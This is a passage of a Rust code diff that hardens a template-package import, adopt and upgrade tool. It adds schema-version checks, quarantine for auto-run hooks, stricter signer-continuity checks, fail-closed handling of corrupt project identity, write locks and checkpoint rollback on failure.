@@ -33,10 +33,11 @@ use template_lc::{detect_container_engine_summary, run_env_live_smoke_harness};
 use template_lc::select_env_live_services;
 
 use crate::fs_atomic::{read_file_mode, sha256_file_streaming};
+use crate::lock::ProjectWriteLock;
 use crate::{
     PmError, atomic_write_bytes_in_sandbox, atomic_write_bytes_in_sandbox_with_mode, checkpoint,
     create_dir_in_sandbox, dir_has_entries, is_forbidden_container_blob_path,
-    is_workspace_excluded, normalize_safe_rel_path,
+    is_workspace_excluded, normalize_safe_rel_path, normalize_workspace_rel_path,
     remove_file_in_sandbox, render_agents_md, render_charter_md, render_constitution_md,
     render_default_run_json, render_default_skill_md, render_default_workspace_toml,
     resolve_sandbox_path_no_symlink, sha256_hex, slugify_name, validate_safe_id,
@@ -123,10 +124,24 @@ pub struct TemplateLock {
     pub pending_renames: Vec<TemplateRenameRule>,
 }
 
+/// Accept only `1.x` schema versions for template lock / manifest (COMP-01 / compatibility.md).
+fn ensure_template_schema_version_1x(schema_version: &str, what: &str) -> Result<(), PmError> {
+    let trimmed = schema_version.trim();
+    let major = trimmed.split('.').next().unwrap_or("");
+    if major == "1" && !trimmed.is_empty() {
+        Ok(())
+    } else {
+        Err(PmError::InvalidParam(format!(
+            "{what} schema_version `{trimmed}` 不受支持（仅接受 1.x）；请升级 wpmmcc-dev 或修正文件版本字段"
+        )))
+    }
+}
+
 /// Read `.template-lock.json` provenance summary for `project_root` if present and valid.
 pub fn read_template_lock_summary(project_root: &Path) -> Option<TemplateLockSummary> {
     let raw = fs::read_to_string(project_root.join(TEMPLATE_LOCK_FILE)).ok()?;
     let lock: TemplateLock = serde_json::from_str(&raw).ok()?;
+    ensure_template_schema_version_1x(&lock.schema_version, ".template-lock.json").ok()?;
     let (resolved_primary, resolved_cat) = if lock.primary_category.is_some() || lock.category.is_some() {
         let (p, c) = normalize_template_category_pair(
             lock.primary_category.as_deref(),
@@ -177,7 +192,7 @@ impl Default for TemplatePackOptions {
 }
 
 /// Options controlling `.tplpkg` import (overwrite, signature enforcement, wizard answers, provenance).
-#[derive(Debug, Clone, Default)]
+#[derive(Debug, Clone)]
 pub struct TemplateImportOptions {
     pub overwrite: bool,
     pub require_signature: bool,
@@ -186,6 +201,30 @@ pub struct TemplateImportOptions {
     pub logical_source: Option<String>,
     pub primary_category: Option<String>,
     pub category: Option<String>,
+    /// STAB-03: when overwriting a non-empty dir whose `wpmmcc.json` is corrupt/unparseable,
+    /// default is fail-closed (do not mint a new `project_id`). Set true only with explicit operator intent.
+    pub allow_mint_new_identity_on_corrupt: bool,
+    /// IMP-06-NARROW: quarantine auto-run hooks (tasks/husky/workflows/envrc/…) under
+    /// `.wpmmcc-dev/quarantine/` instead of writing them in-place. Official/trusted imports
+    /// should set this `false`.
+    pub quarantine_auto_run_hooks: bool,
+}
+
+impl Default for TemplateImportOptions {
+    fn default() -> Self {
+        Self {
+            overwrite: false,
+            require_signature: false,
+            wizard_answers: BTreeMap::new(),
+            origin_kind: None,
+            logical_source: None,
+            primary_category: None,
+            category: None,
+            allow_mint_new_identity_on_corrupt: false,
+            // Fail-closed for local/third-party imports; official instantiate opts out.
+            quarantine_auto_run_hooks: true,
+        }
+    }
 }
 
 /// Options controlling living `.tplpkg` upgrade (conflict acceptance, opt-in managed paths, deletions, renames, wizard overrides).
@@ -198,6 +237,10 @@ pub struct TemplateUpgradeOptions {
     pub wizard_answers: BTreeMap<String, String>,
     pub enforce_same_signer: bool,
     pub allow_signer_change: bool,
+    /// IMP-10: official signer-continuity exemption from `index.sqlite` origin
+    /// (`official_template`) or a verified official signature path — **never** from
+    /// editable lock `origin_kind`.
+    pub trusted_official_origin: bool,
 }
 
 /// Default scaffold files owned by living template upgrades (never user business code).
@@ -400,6 +443,8 @@ pub fn pack_template_with_options(
 
     // Secret firewall & snapshot bytes into memory so hashed bytes match archived bytes identically.
     let mut scaffold_entries: Vec<(String, Vec<u8>)> = Vec::with_capacity(files.len());
+    // COMP-02: preserve executable bit as 0755 vs 0644 (setuid/setgid stripped).
+    let mut scaffold_modes: BTreeMap<String, u32> = BTreeMap::new();
     let mut custom_wizard_bytes: Option<Vec<u8>> = None;
     for (rel_posix, abs_path) in &files {
         if is_forbidden_container_blob_path(rel_posix) {
@@ -443,6 +488,8 @@ pub fn pack_template_with_options(
         if opts.clean_skeleton {
             bytes = parameterize_governance_file(rel_posix, bytes, src_project.as_ref());
         }
+        let mode = sanitize_tplpkg_mode(read_file_mode(abs_path).unwrap_or(0o644));
+        scaffold_modes.insert(rel_posix.clone(), mode);
         scaffold_entries.push((rel_posix.clone(), bytes));
     }
 
@@ -626,11 +673,20 @@ pub fn pack_template_with_options(
         let mut builder = tar::Builder::new(encoder);
 
         let manifest_bytes = serde_json::to_vec_pretty(&manifest)?;
-        append_in_memory_file(&mut builder, "template.json", &manifest_bytes)?;
-        append_in_memory_file(&mut builder, "wizard.schema.json", &wizard_bytes)?;
+        append_in_memory_file(&mut builder, "template.json", &manifest_bytes, 0o644)?;
+        append_in_memory_file(&mut builder, "wizard.schema.json", &wizard_bytes, 0o644)?;
 
         for (rel_posix, bytes) in &scaffold_entries {
-            append_in_memory_file(&mut builder, &format!("scaffold/{rel_posix}"), bytes)?;
+            let mode = scaffold_modes
+                .get(rel_posix)
+                .copied()
+                .unwrap_or(0o644);
+            append_in_memory_file(
+                &mut builder,
+                &format!("scaffold/{rel_posix}"),
+                bytes,
+                mode,
+            )?;
         }
 
         let encoder = builder
@@ -668,7 +724,8 @@ pub const VALIDATION_BUNDLE_SCHEMA_VERSION: &str = "1.0";
 /// - **L-A / static**: preview + recipe validity (no write).
 /// - **L-B / instantiate**: temporary import + load `workspace.toml` / `wpmmcc.json`.
 /// - **L-C / env_live**: L-B + container engine + compose pull/up/health/digest/down `-v`
-///   when `WPMMCC_VALIDATE_LC_SMOKE=1` or `CI=true`; otherwise Fail-Closed (Q10 / W2.4).
+///   when `WPMMCC_VALIDATE_LC_SMOKE=1` (explicit opt-in only; `CI=true` alone does not enable);
+///   otherwise Fail-Closed (Q10 / W2.4). Smoke never grants B3 project exec trust.
 pub fn validate_template(
     tplpkg_path: &Path,
     level: TemplateValidationLevel,
@@ -739,7 +796,8 @@ pub fn validate_template(
                     "L-C: 检测到引擎 `{engine}`；未设置 WPMMCC_VALIDATE_LC_SMOKE=1（跳过真实 smoke）"
                 ));
                 errors.push(
-                    "L-C: 未启用 smoke（需 WPMMCC_VALIDATE_LC_SMOKE=1 或 CI=true）".to_string(),
+                    "L-C: 未启用 smoke（需显式设置 WPMMCC_VALIDATE_LC_SMOKE=1；CI=true 不再自动开启）"
+                        .to_string(),
                 );
                 smoke_results.push(smoke_failure(
                     "_harness",
@@ -840,17 +898,24 @@ fn sign_validation_bundle_from_configured_verifier(
     Ok(())
 }
 
-/// Opt-in compose smoke: `WPMMCC_VALIDATE_LC_SMOKE=1`, or GitHub Actions `CI=true`.
-/// Otherwise fail closed so static/instantiate validation never claims runtime evidence.
+/// Opt-in compose smoke: **only** `WPMMCC_VALIDATE_LC_SMOKE=1|true|yes|on`.
+///
+/// `CI=true` alone must **not** enable smoke (AGT-01): generic CI env vars must not open a
+/// compose-exec path that skips the B3 project trust gate. CI jobs that need L-C must set
+/// `WPMMCC_VALIDATE_LC_SMOKE=1` explicitly. Smoke always runs in an ephemeral temp dir and
+/// never writes `exec_trusted_by_human` / project index trust.
 fn lc_smoke_enabled() -> bool {
-    if let Ok(v) = std::env::var("WPMMCC_VALIDATE_LC_SMOKE") {
-        let t = v.trim().to_ascii_lowercase();
-        return matches!(t.as_str(), "1" | "true" | "yes" | "on");
+    lc_smoke_enabled_from_env(std::env::var("WPMMCC_VALIDATE_LC_SMOKE").ok().as_deref())
+}
+
+fn lc_smoke_enabled_from_env(smoke_flag: Option<&str>) -> bool {
+    match smoke_flag {
+        Some(v) => {
+            let t = v.trim().to_ascii_lowercase();
+            matches!(t.as_str(), "1" | "true" | "yes" | "on")
+        }
+        None => false,
     }
-    matches!(
-        std::env::var("CI").ok().as_deref().map(str::trim),
-        Some("true") | Some("1")
-    )
 }
 
 fn smoke_failure(service_id: &str, detail: impl Into<String>) -> TemplateSmokeResult {
@@ -1133,7 +1198,16 @@ pub fn import_template_with_wizard(
         ));
     }
 
-    let managed_set: BTreeSet<String> = parsed.report.manifest.managed_paths.iter().cloned().collect();
+    // IMP-05: never trust manifest managed_paths for business-code paths.
+    // Preview already surfaces non-fatal warnings; import only filters the lock set.
+    let managed_set: BTreeSet<String> = parsed
+        .report
+        .manifest
+        .managed_paths
+        .iter()
+        .filter(|p| is_safe_template_manageable_path(p))
+        .cloned()
+        .collect();
     let mut rendered_scaffold: Vec<(String, Vec<u8>)> = Vec::new();
     for (rel_posix, raw_content) in &parsed.scaffold_files {
         if is_workspace_excluded(rel_posix) {
@@ -1152,15 +1226,31 @@ pub fn import_template_with_wizard(
     }
 
     // Read existing `wpmmcc.json` read-only (if overwriting) without touching disk yet.
+    // STAB-03: corrupt/unparseable identity must fail closed (never silently mint a new project_id).
     let existing_dest_project: Option<WpmmccProject> = if opts.overwrite
         && dest_non_empty
         && dest_dir.is_dir()
     {
         let canonical_existing = fs::canonicalize(dest_dir)?;
         let existing_meta_path = resolve_sandbox_path_no_symlink(&canonical_existing, "wpmmcc.json")?;
-        fs::read_to_string(&existing_meta_path)
-            .ok()
-            .and_then(|raw| serde_json::from_str::<WpmmccProject>(&raw).ok())
+        if existing_meta_path.is_file() {
+            let raw = fs::read_to_string(&existing_meta_path).map_err(|e| {
+                PmError::InvalidParam(format!(
+                    "覆盖导入无法读取目标 wpmmcc.json（拒绝静默重建身份）: {e}"
+                ))
+            })?;
+            match serde_json::from_str::<WpmmccProject>(&raw) {
+                Ok(p) => Some(p),
+                Err(_) if opts.allow_mint_new_identity_on_corrupt => None,
+                Err(e) => {
+                    return Err(PmError::InvalidParam(format!(
+                        "目标目录已有损坏的 wpmmcc.json，覆盖导入拒绝静默重建身份: {e}；请先修复或备份，或显式设置 allow_mint_new_identity_on_corrupt"
+                    )));
+                }
+            }
+        } else {
+            None
+        }
     } else {
         None
     };
@@ -1306,13 +1396,42 @@ pub fn import_template_with_wizard(
 
     let mut managed_hashes = BTreeMap::new();
     let mut imported_files_count = 0u32;
+    let mut quarantine_entries: Vec<crate::agent_ide_behavior::QuarantineEntry> = Vec::new();
 
     for (rel_posix, rendered) in &rendered_scaffold {
-        atomic_write_bytes_in_sandbox(&canonical_stage, rel_posix, rendered)?;
+        // COMP-02: restore sanitized executable bit from the archive (0644 or 0755 only).
+        let mode = parsed.scaffold_modes.get(rel_posix).copied();
+        let quarantine_hook = opts.quarantine_auto_run_hooks
+            && matches!(
+                crate::agent_ide_behavior::classify_agent_ide_path(rel_posix),
+                Some((_, true))
+            );
+        if quarantine_hook {
+            crate::agent_ide_behavior::stage_auto_run_into_quarantine(
+                &canonical_stage,
+                rel_posix,
+                rendered,
+                mode,
+                &mut quarantine_entries,
+            )?;
+            imported_files_count = imported_files_count.saturating_add(1);
+            // Do not treat quarantined paths as live managed files until human release.
+            continue;
+        }
+        atomic_write_bytes_in_sandbox_with_mode(&canonical_stage, rel_posix, rendered, mode)?;
         imported_files_count = imported_files_count.saturating_add(1);
         if managed_set.contains(rel_posix) {
             managed_hashes.insert(rel_posix.clone(), sha256_hex(rendered));
         }
+    }
+
+    if !quarantine_entries.is_empty() {
+        crate::agent_ide_behavior::write_quarantine_manifest(
+            &canonical_stage,
+            &quarantine_entries,
+        )?;
+        // Ensure quarantine root is present even if only nested files were written.
+        create_dir_in_sandbox(&canonical_stage, crate::agent_ide_behavior::QUARANTINE_DIR)?;
     }
 
     // Ensure project governance skeleton & fresh (or preserved on overwrite) unique identity
@@ -1403,7 +1522,10 @@ pub fn import_template_with_wizard(
     let staged_lock = fs::read_to_string(canonical_stage.join(TEMPLATE_LOCK_FILE))?;
     let _: TemplateLock = serde_json::from_str(&staged_lock)?;
 
-    // Commit staged directory atomically into `dest_dir` (with backup + rollback on overwrite).
+    // STAB-04: serialize imports into an existing destination; empty-dir in-place commit
+    // must be as safe as overwrite (checkpoint + rollback), never a bare commit.
+    // Hold ProjectWriteLock until this function returns (covers post-commit metadata window).
+    let mut write_lock: Option<ProjectWriteLock> = None;
     let canonical_dest = if !dest_dir.exists() {
         fs::rename(&stage_path, dest_dir)?;
         stage_guard.defuse();
@@ -1413,53 +1535,67 @@ pub fn import_template_with_wizard(
         if ds_store.is_file() {
             let _ = fs::remove_file(&ds_store);
         }
-        if fs::remove_dir(dest_dir).is_ok() && fs::rename(&stage_path, dest_dir).is_ok() {
+        // Prefer atomic directory swap when the empty dir can be removed cleanly.
+        let swap_ok = if stab04_force_empty_dir_fallback() {
+            false
+        } else {
+            fs::remove_dir(dest_dir).is_ok() && fs::rename(&stage_path, dest_dir).is_ok()
+        };
+        if swap_ok {
             stage_guard.defuse();
             fs::canonicalize(dest_dir)?
         } else {
+            // Fallback in-place commit: lock + checkpoint + rollback (parity with overwrite).
             fs::create_dir_all(dest_dir)?;
+            write_lock = Some(ProjectWriteLock::acquire(dest_dir)?);
             let canon = fs::canonicalize(dest_dir)?;
-            commit_staged_tree_into_dest(&canonical_stage, &canon)?;
+            let safety_cp = checkpoint::create_checkpoint(
+                &canon,
+                "Auto backup before template import empty-dir fallback",
+            )?;
+            if let Err(err) = commit_staged_tree_into_dest(&canonical_stage, &canon) {
+                return Err(recover_after_template_mutation_failure(
+                    &canon,
+                    &safety_cp.checkpoint_id,
+                    err,
+                    "暂存模板提交空目录回落",
+                ));
+            }
             canon
         }
     } else {
-        // Explicit overwrite of a non-empty directory: capture safety snapshot and roll back on any failure.
+        // Explicit overwrite of a non-empty directory: ProjectWriteLock + safety snapshot.
+        write_lock = Some(ProjectWriteLock::acquire(dest_dir)?);
         let canon = fs::canonicalize(dest_dir)?;
         let safety_cp = checkpoint::create_checkpoint(
             &canon,
             "Auto backup before template import overwrite",
         )?;
         if let Err(err) = commit_staged_tree_into_dest(&canonical_stage, &canon) {
-            #[cfg(test)]
-            let restore = if r07_force_restore_failure() {
-                Err(PmError::ArchiveError(
-                    "injected restore failure for R07".into(),
-                ))
-            } else {
-                checkpoint::restore_checkpoint(&canon, &safety_cp.checkpoint_id)
-            };
-            #[cfg(not(test))]
-            let restore = checkpoint::restore_checkpoint(&canon, &safety_cp.checkpoint_id);
-            return Err(format_overwrite_commit_failure(
+            return Err(recover_after_template_mutation_failure(
+                &canon,
                 &safety_cp.checkpoint_id,
-                &err,
-                restore.err(),
+                err,
+                "暂存模板提交覆盖",
             ));
         }
         canon
     };
 
-    Ok(TemplateImportReport {
+    let report = TemplateImportReport {
         project,
         project_dir: canonical_dest.to_string_lossy().to_string(),
         template_id: lock.template_id,
         template_version: lock.template_version,
         imported_files_count,
         managed_files_count: lock.managed_files.len().min(u32::MAX as usize) as u32,
-    })
+    };
+    drop(write_lock);
+    Ok(report)
 }
 
 /// R07: distinguish successful safety-snapshot rollback vs restore failure (not rolled back).
+#[cfg(test)]
 fn format_overwrite_commit_failure(
     safety_checkpoint_id: &str,
     commit_err: &PmError,
@@ -1475,9 +1611,71 @@ fn format_overwrite_commit_failure(
     }
 }
 
+/// STAB-01: after a mid-flight upgrade/adopt/overwrite mutation error, attempt checkpoint restore;
+/// on restore failure always persist `needs_recovery` and return `RecoveryRequired` (never Ok).
+fn recover_after_template_mutation_failure(
+    root: &Path,
+    safety_checkpoint_id: &str,
+    mutation_err: PmError,
+    action_label: &str,
+) -> PmError {
+    #[cfg(test)]
+    let restore = if r07_force_restore_failure() {
+        Err(PmError::ArchiveError(
+            "injected restore failure for STAB-01".into(),
+        ))
+    } else {
+        checkpoint::restore_checkpoint(root, safety_checkpoint_id)
+    };
+    #[cfg(not(test))]
+    let restore = checkpoint::restore_checkpoint(root, safety_checkpoint_id);
+
+    match restore {
+        Ok(_) => PmError::ArchiveError(format!(
+            "{action_label}中途失败（已回滚至安全快照 safety_checkpoint_id={safety_checkpoint_id}）: {mutation_err}"
+        )),
+        Err(restore_err) => {
+            let reason = format!(
+                "{action_label}中途失败且安全快照恢复失败（待人工处理，非已回滚）: mutation={mutation_err}; restore={restore_err}"
+            );
+            checkpoint::recovery_required_after_marker_write(root, &reason, safety_checkpoint_id)
+        }
+    }
+}
+
 #[cfg(test)]
 thread_local! {
     static R07_FORCE_RESTORE_FAILURE: std::cell::Cell<bool> = const { std::cell::Cell::new(false) };
+    static STAB04_FORCE_EMPTY_DIR_FALLBACK: std::cell::Cell<bool> =
+        const { std::cell::Cell::new(false) };
+}
+
+#[cfg(not(test))]
+fn stab04_force_empty_dir_fallback() -> bool {
+    false
+}
+
+#[cfg(test)]
+fn stab04_force_empty_dir_fallback() -> bool {
+    STAB04_FORCE_EMPTY_DIR_FALLBACK.with(|flag| flag.get())
+}
+
+#[cfg(test)]
+struct Stab04ForceEmptyFallbackGuard;
+
+#[cfg(test)]
+impl Stab04ForceEmptyFallbackGuard {
+    fn arm() -> Self {
+        STAB04_FORCE_EMPTY_DIR_FALLBACK.with(|flag| flag.set(true));
+        Self
+    }
+}
+
+#[cfg(test)]
+impl Drop for Stab04ForceEmptyFallbackGuard {
+    fn drop(&mut self) {
+        STAB04_FORCE_EMPTY_DIR_FALLBACK.with(|flag| flag.set(false));
+    }
 }
 
 #[cfg(test)]
@@ -1615,137 +1813,158 @@ pub fn adopt_template_with_options(
     let requested_managed: BTreeSet<String> =
         parsed.report.manifest.managed_paths.iter().cloned().collect();
 
-    let safety_cp = checkpoint::create_checkpoint(
+    // PERF-06: adopt also prefers managed_paths incremental checkpoint with full fallback.
+    let adopt_paths: Vec<String> = requested_managed.iter().cloned().collect();
+    let safety_cp = checkpoint::create_upgrade_safety_checkpoint(
         &canonical_root,
         &format!(
             "Auto backup before template adopt ({})",
             parsed.report.manifest.template_id
         ),
+        &adopt_paths,
     )?;
 
-    let raw_primary = parsed.report.manifest.primary_category.as_deref();
-    let raw_leaf = parsed.report.manifest.category.as_deref();
-    let (lock_primary_cat, lock_cat) = if raw_primary.is_some() || raw_leaf.is_some() {
-        let (p, c) = normalize_template_category_pair(raw_primary, raw_leaf);
-        (Some(p), Some(c))
-    } else {
-        (None, None)
-    };
+    let adopt_outcome = (|| -> Result<TemplateUpgradeReport, PmError> {
+        let raw_primary = parsed.report.manifest.primary_category.as_deref();
+        let raw_leaf = parsed.report.manifest.category.as_deref();
+        let (lock_primary_cat, lock_cat) = if raw_primary.is_some() || raw_leaf.is_some() {
+            let (p, c) = normalize_template_category_pair(raw_primary, raw_leaf);
+            (Some(p), Some(c))
+        } else {
+            (None, None)
+        };
 
-    let mut lock = TemplateLock {
-        schema_version: "1.0".to_string(),
-        template_id: parsed.report.manifest.template_id.clone(),
-        template_version: parsed.report.manifest.version.clone(),
-        primary_category: lock_primary_cat,
-        category: lock_cat,
-        source_path: tplpkg_path.display().to_string(),
-        origin_kind: Some("adopted".to_string()),
-        logical_source: None,
-        signer_public_key_b64: parsed.report.signer_public_key_b64.clone(),
-        managed_files: BTreeMap::new(),
-        updated_at: Utc::now().to_rfc3339(),
-        wizard_answers: effective_answers.clone(),
-        pending_target_version: None,
-        pending_managed_paths: Vec::new(),
-        removed_managed_paths: Vec::new(),
-        pending_renames: Vec::new(),
-    };
+        let mut lock = TemplateLock {
+            schema_version: "1.0".to_string(),
+            template_id: parsed.report.manifest.template_id.clone(),
+            template_version: parsed.report.manifest.version.clone(),
+            primary_category: lock_primary_cat,
+            category: lock_cat,
+            source_path: tplpkg_path.display().to_string(),
+            origin_kind: Some("adopted".to_string()),
+            logical_source: None,
+            signer_public_key_b64: parsed.report.signer_public_key_b64.clone(),
+            managed_files: BTreeMap::new(),
+            updated_at: Utc::now().to_rfc3339(),
+            wizard_answers: effective_answers.clone(),
+            pending_target_version: None,
+            pending_managed_paths: Vec::new(),
+            removed_managed_paths: Vec::new(),
+            pending_renames: Vec::new(),
+        };
 
-    let mut updated_files: Vec<String> = Vec::new();
-    let mut conflicted_files: Vec<TemplateConflictItem> = Vec::new();
-    let mut conflict_warnings: Vec<String> = Vec::new();
-    let mut fully_applied = true;
+        let mut updated_files: Vec<String> = Vec::new();
+        let mut conflicted_files: Vec<TemplateConflictItem> = Vec::new();
+        let mut conflict_warnings: Vec<String> = Vec::new();
+        let mut fully_applied = true;
 
-    for (rel_posix, raw_content) in &parsed.scaffold_files {
-        if !requested_managed.contains(rel_posix) || is_workspace_excluded(rel_posix) {
-            continue;
-        }
-        if !is_safe_template_manageable_path(rel_posix) {
-            continue;
-        }
-        let target = resolve_sandbox_path_no_symlink(&canonical_root, rel_posix)?;
-        let new_rel = format!("{rel_posix}.template-new");
-        resolve_sandbox_path_no_symlink(&canonical_root, &new_rel)?;
-        let rendered = render_template_file_bytes(
-            rel_posix,
-            raw_content,
-            &project.name,
-            &project.slug,
-            &parsed.report.wizard_fields,
-            &effective_answers,
-        )?;
-        validate_rendered_structured_file(rel_posix, &rendered)?;
-
-        if target.is_file() {
-            let cur_bytes = fs::read(&target)?;
-            if cur_bytes == rendered {
-                lock.managed_files
-                    .insert(rel_posix.clone(), sha256_hex(&rendered));
+        for (rel_posix, raw_content) in &parsed.scaffold_files {
+            if !requested_managed.contains(rel_posix) || is_workspace_excluded(rel_posix) {
                 continue;
             }
-            // Empty-baseline adopt: any differing existing file is a conflict (Q19).
-            let existing_mode = read_file_mode(&target);
-            if accept_conflicts_set.contains(rel_posix.as_str()) {
+            if !is_safe_template_manageable_path(rel_posix) {
+                continue;
+            }
+            let target = resolve_sandbox_path_no_symlink(&canonical_root, rel_posix)?;
+            let new_rel = format!("{rel_posix}.template-new");
+            resolve_sandbox_path_no_symlink(&canonical_root, &new_rel)?;
+            let rendered = render_template_file_bytes(
+                rel_posix,
+                raw_content,
+                &project.name,
+                &project.slug,
+                &parsed.report.wizard_fields,
+                &effective_answers,
+            )?;
+            validate_rendered_structured_file(rel_posix, &rendered)?;
+
+            if target.is_file() {
+                let cur_bytes = fs::read(&target)?;
+                if cur_bytes == rendered {
+                    lock.managed_files
+                        .insert(rel_posix.clone(), sha256_hex(&rendered));
+                    continue;
+                }
+                // Empty-baseline adopt: any differing existing file is a conflict (Q19).
+                let existing_mode = read_file_mode(&target);
+                if accept_conflicts_set.contains(rel_posix.as_str()) {
+                    atomic_write_bytes_in_sandbox_with_mode(
+                        &canonical_root,
+                        rel_posix,
+                        &rendered,
+                        existing_mode,
+                    )?;
+                    let _ = remove_file_in_sandbox(&canonical_root, &new_rel);
+                    lock.managed_files
+                        .insert(rel_posix.clone(), sha256_hex(&rendered));
+                    updated_files.push(rel_posix.clone());
+                } else {
+                    fully_applied = false;
+                    atomic_write_bytes_in_sandbox_with_mode(
+                        &canonical_root,
+                        &new_rel,
+                        &rendered,
+                        existing_mode,
+                    )?;
+                    let diff_preview = build_concise_unified_diff(rel_posix, &cur_bytes, &rendered);
+                    conflicted_files.push(TemplateConflictItem {
+                        path: rel_posix.clone(),
+                        new_file_path: new_rel.clone(),
+                        diff_preview,
+                    });
+                    conflict_warnings.push(format!(
+                        "采纳冲突：`{rel_posix}` 已存在且与模板不同，已写入 `{new_rel}`；确认后传入 accept_conflicts（回滚：checkpoint restore --id {}）",
+                        safety_cp.checkpoint_id
+                    ));
+                }
+            } else {
+                let mode = parsed.scaffold_modes.get(rel_posix).copied();
                 atomic_write_bytes_in_sandbox_with_mode(
                     &canonical_root,
                     rel_posix,
                     &rendered,
-                    existing_mode,
+                    mode,
                 )?;
-                let _ = remove_file_in_sandbox(&canonical_root, &new_rel);
                 lock.managed_files
                     .insert(rel_posix.clone(), sha256_hex(&rendered));
                 updated_files.push(rel_posix.clone());
-            } else {
-                fully_applied = false;
-                atomic_write_bytes_in_sandbox_with_mode(
-                    &canonical_root,
-                    &new_rel,
-                    &rendered,
-                    existing_mode,
-                )?;
-                let diff_preview = build_concise_unified_diff(rel_posix, &cur_bytes, &rendered);
-                conflicted_files.push(TemplateConflictItem {
-                    path: rel_posix.clone(),
-                    new_file_path: new_rel.clone(),
-                    diff_preview,
-                });
-                conflict_warnings.push(format!(
-                    "采纳冲突：`{rel_posix}` 已存在且与模板不同，已写入 `{new_rel}`；确认后传入 accept_conflicts（回滚：checkpoint restore --id {}）",
-                    safety_cp.checkpoint_id
-                ));
             }
-        } else {
-            atomic_write_bytes_in_sandbox(&canonical_root, rel_posix, &rendered)?;
-            lock.managed_files
-                .insert(rel_posix.clone(), sha256_hex(&rendered));
-            updated_files.push(rel_posix.clone());
         }
-    }
 
-    lock.updated_at = Utc::now().to_rfc3339();
-    if !fully_applied {
-        lock.pending_target_version = Some(parsed.report.manifest.version.clone());
-    }
-    let lock_bytes = format!("{}\n", serde_json::to_string_pretty(&lock)?);
-    atomic_write_bytes_in_sandbox(&canonical_root, TEMPLATE_LOCK_FILE, lock_bytes.as_bytes())?;
+        lock.updated_at = Utc::now().to_rfc3339();
+        if !fully_applied {
+            lock.pending_target_version = Some(parsed.report.manifest.version.clone());
+        }
+        let lock_bytes = format!("{}\n", serde_json::to_string_pretty(&lock)?);
+        atomic_write_bytes_in_sandbox(&canonical_root, TEMPLATE_LOCK_FILE, lock_bytes.as_bytes())?;
 
-    Ok(TemplateUpgradeReport {
-        template_id: parsed.report.manifest.template_id.clone(),
-        from_version: "0.0.0-adopt".to_string(),
-        to_version: parsed.report.manifest.version.clone(),
-        safety_checkpoint_id: safety_cp.checkpoint_id,
-        updated_files,
-        preserved_user_files: Vec::new(),
-        conflict_warnings,
-        conflicted_files,
-        pending_managed_paths: Vec::new(),
-        fully_applied,
-        removed_managed_paths: Vec::new(),
-        deleted_files: Vec::new(),
-        pending_renames: Vec::new(),
-        renamed_files: Vec::new(),
-    })
+        Ok(TemplateUpgradeReport {
+            template_id: parsed.report.manifest.template_id.clone(),
+            from_version: "0.0.0-adopt".to_string(),
+            to_version: parsed.report.manifest.version.clone(),
+            safety_checkpoint_id: safety_cp.checkpoint_id.clone(),
+            updated_files,
+            preserved_user_files: Vec::new(),
+            conflict_warnings,
+            conflicted_files,
+            pending_managed_paths: Vec::new(),
+            fully_applied,
+            removed_managed_paths: Vec::new(),
+            deleted_files: Vec::new(),
+            pending_renames: Vec::new(),
+            renamed_files: Vec::new(),
+        })
+    })();
+
+    match adopt_outcome {
+        Ok(report) => Ok(report),
+        Err(e) => Err(recover_after_template_mutation_failure(
+            &canonical_root,
+            &safety_cp.checkpoint_id,
+            e,
+            "模板采纳",
+        )),
+    }
 }
 
 /// Perform a living upgrade on an imported project using safe defaults (preserving user-modified files
@@ -1769,6 +1988,7 @@ pub fn upgrade_template_with_options(
     let lock_raw = fs::read_to_string(&lock_path)
         .map_err(|_| PmError::NotFound("当前项目缺少 .template-lock.json，无法执行模板平滑升级".to_string()))?;
     let mut lock: TemplateLock = serde_json::from_str(&lock_raw)?;
+    ensure_template_schema_version_1x(&lock.schema_version, ".template-lock.json")?;
 
     let proj_raw = fs::read_to_string(canonical_root.join("wpmmcc.json"))?;
     let project: WpmmccProject = serde_json::from_str(&proj_raw)?;
@@ -1786,16 +2006,35 @@ pub fn upgrade_template_with_options(
             lock.template_id, parsed.report.manifest.template_id
         )));
     }
-    if opts.enforce_same_signer
-        && !opts.allow_signer_change
-        && lock.origin_kind.as_deref() != Some("official_builtin")
-        && let Some(ref locked_pk) = lock.signer_public_key_b64
-        && parsed.report.signer_public_key_b64.as_deref() != Some(locked_pk.as_str())
-    {
-        return Err(PmError::SecurityBlocked(
-            "升级模板包的签名公钥与当前项目锁定的作者公钥不一致（如确认作者更换密钥请开启允许换签后重试）"
-                .to_string(),
-        ));
+    // IMP-10: never trust editable lock `origin_kind` for official exemption.
+    // Exemption requires index/signed origin (`trusted_official_origin`) or explicit allow_signer_change.
+    if opts.enforce_same_signer && !opts.allow_signer_change && !opts.trusted_official_origin {
+        match (
+            lock.signer_public_key_b64.as_deref(),
+            parsed.report.signer_public_key_b64.as_deref(),
+        ) {
+            // Signed baseline must not silently accept an unsigned package (downgrade).
+            (Some(_locked_pk), None) => {
+                return Err(PmError::SecurityBlocked(
+                    "升级模板包未包含数字签名/签名公钥，与当前项目已锁定的作者公钥不一致（如确认换签或改用未签名包请开启允许换签后重试）"
+                        .to_string(),
+                ));
+            }
+            (Some(locked_pk), Some(next_pk)) if locked_pk != next_pk => {
+                return Err(PmError::SecurityBlocked(
+                    "升级模板包的签名公钥与当前项目锁定的作者公钥不一致（如确认作者更换密钥请开启允许换签后重试）"
+                        .to_string(),
+                ));
+            }
+            // Unsigned → first signer must be human-confirmed (allow_signer_change).
+            (None, Some(_)) => {
+                return Err(PmError::SecurityBlocked(
+                    "当前项目尚未锁定签名公钥，升级包首次引入签名者需要人工确认（请开启允许换签/确认首签后重试）"
+                        .to_string(),
+                ));
+            }
+            _ => {}
+        }
     }
 
     let mut merged_answers = lock.wizard_answers.clone();
@@ -1812,11 +2051,22 @@ pub fn upgrade_template_with_options(
     let from_version = lock.template_version.clone();
     let to_version = parsed.report.manifest.version.clone();
 
+    // IMP-05: re-filter lock managed set so a poisoned prior lock cannot keep business paths managed.
     let lock_managed: BTreeSet<String> = if lock.managed_files.is_empty() {
         default_managed_paths().into_iter().collect()
     } else {
-        lock.managed_files.keys().cloned().collect()
+        lock.managed_files
+            .keys()
+            .filter(|p| is_safe_template_manageable_path(p))
+            .cloned()
+            .collect()
     };
+    let unsafe_lock_managed: Vec<String> = lock
+        .managed_files
+        .keys()
+        .filter(|p| !is_safe_template_manageable_path(p))
+        .cloned()
+        .collect();
     let requested_managed: BTreeSet<String> =
         parsed.report.manifest.managed_paths.iter().cloned().collect();
     let accept_conflicts_set: BTreeSet<&str> =
@@ -1873,8 +2123,12 @@ pub fn upgrade_template_with_options(
     }
 
